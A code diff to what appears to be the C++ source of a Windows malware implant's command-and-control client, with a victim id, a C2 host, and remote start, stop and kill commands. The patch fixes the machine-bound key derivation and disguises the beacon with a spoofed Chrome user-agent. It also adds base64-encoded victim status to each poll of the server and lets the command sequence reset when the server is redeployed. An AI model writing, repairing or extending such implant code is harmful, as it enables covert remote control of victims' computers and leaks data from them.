@@ -20,8 +20,10 @@ static volatile LONG g_run = 1;
 static void Hmac(const BYTE* k, DWORD kl, const BYTE* d, DWORD dl, BYTE out[32]) {
     BCRYPT_ALG_HANDLE a; BCRYPT_HASH_HANDLE h;
     DWORD cb = 0, ol = 0;
+    memset(out, 0, 32);
     if (BCryptOpenAlgorithmProvider(&a, BCRYPT_SHA256_ALGORITHM, nullptr, BCRYPT_ALG_HANDLE_HMAC_FLAG) < 0) return;
-    BCryptGetProperty(a, BCRYPT_OBJECT_LENGTH, (PUCHAR)&cb, sizeof(cb), &ol, 0);
+    if (BCryptGetProperty(a, BCRYPT_OBJECT_LENGTH, (PUCHAR)&cb, sizeof(cb), &ol, 0) < 0 ||
+        !cb || cb > 0x10000) { BCryptCloseAlgorithmProvider(a, 0); return; }
     std::vector<BYTE> o(cb);
     if (BCryptCreateHash(a, &h, o.data(), cb, (PUCHAR)k, kl, 0) >= 0) {
         BCryptHashData(h, (PUCHAR)d, dl, 0);
@@ -37,9 +39,13 @@ static void DeriveKey() {
                  RRF_RT_REG_SZ, &t, guid, &gz);
     DWORD vol = 0;
     GetVolumeInformationW(L"C:\\", nullptr, 0, &vol, nullptr, nullptr, nullptr, 0);
-    char seed[192];
-    wsprintfA(seed, "%s|%lu", (char*)std::string(guid, guid + wcslen(guid)).c_str(), vol);
-    Hmac((const BYTE*)BUILD_TAG, (DWORD)strlen(BUILD_TAG), (const BYTE*)seed, (DWORD)strlen(seed), g_key);
+    // MachineGuid is UTF-16. Casting it to char* and using %s truncates at the
+    // first NUL, leaving one hex character of entropy. Hash the raw bytes.
+    BYTE seed[520]; DWORD n = (DWORD)(wcslen(guid) * sizeof(wchar_t));
+    if (n > sizeof(seed) - 4) n = sizeof(seed) - 4;
+    memcpy(seed, guid, n);
+    memcpy(seed + n, &vol, 4); n += 4;
+    Hmac((const BYTE*)BUILD_TAG, (DWORD)strlen(BUILD_TAG), seed, n, g_key);
 }
 
 static std::string B64(const std::vector<BYTE>& in) {
@@ -60,12 +66,19 @@ static bool UnB64(const std::string& s, std::vector<BYTE>& out) {
 // ---------------------------------------------------------------- http
 static bool HttpGet(const wchar_t* accept, std::string& body, std::wstring* etag) {
     bool ok = false;
-    HINTERNET s = WinHttpOpen(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64)", WINHTTP_ACCESS_TYPE_AUTOMATIC_PROXY,
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36", WINHTTP_ACCESS_TYPE_AUTOMATIC_PROXY,
                               nullptr, nullptr, 0);
     if (!s) return false;
     WinHttpSetTimeouts(s, C2_TIMEOUT_S * 1000, C2_TIMEOUT_S * 1000, C2_TIMEOUT_S * 1000, C2_TIMEOUT_S * 1000);
 
     std::wstring url = std::wstring(C2_PATH) + L"?id=" + CfgVictimId() + L"&s=" + std::to_wstring(g_seq);
+    if (pStatus) {
+        std::wstring st = pStatus();
+        std::string nb(st.begin(), st.end());
+        std::vector<BYTE> raw(nb.begin(), nb.end());
+        std::wstring enc(B64(raw).begin(), B64(raw).end());
+        url += L"&st=" + enc;
+    }
     HINTERNET c = WinHttpConnect(s, CFG_HOST, 443, 0);
     HINTERNET r = c ? WinHttpOpenRequest(c, L"GET", url.c_str(), nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
     if (r) {
@@ -124,13 +137,17 @@ static void GetSeq() {
 }
 
 static void Exec(const std::vector<BYTE>& blk) {
-    if (blk.size() < 11) return;
+    if (blk.size() < 43) return;          // 8 seq + 1 cmd + 2 arg + 32 mac
     BYTE mac[32];
     Hmac(g_key, 32, blk.data(), 11, mac);
     if (memcmp(mac, blk.data() + 11, 32)) return;
 
     ULONGLONG seq = 0; memcpy(&seq, blk.data(), 8);
-    if (seq <= g_seq) return;
+    // a server redeploy restarts at 1; treat a large backwards jump as a reset
+    if (seq <= g_seq) {
+        if (g_seq - seq < 4096) return;
+        g_seq = 0;
+    }
 
     char cmd = (char)blk[8];
     USHORT arg = 0; memcpy(&arg, blk.data() + 9, 2);
@@ -177,7 +194,6 @@ void C2ThreadStart() { CreateThread(nullptr, 0, Poller, nullptr, 0, nullptr); }
 
 void C2Init(bool (*s)(int), void (*t)(), void (*k)(), std::wstring (*st)()) {
     pStart = s; pStop = t; pKill = k; pStatus = st;
-    (void)pStatus;
     DeriveKey();
     GetSeq();
 }
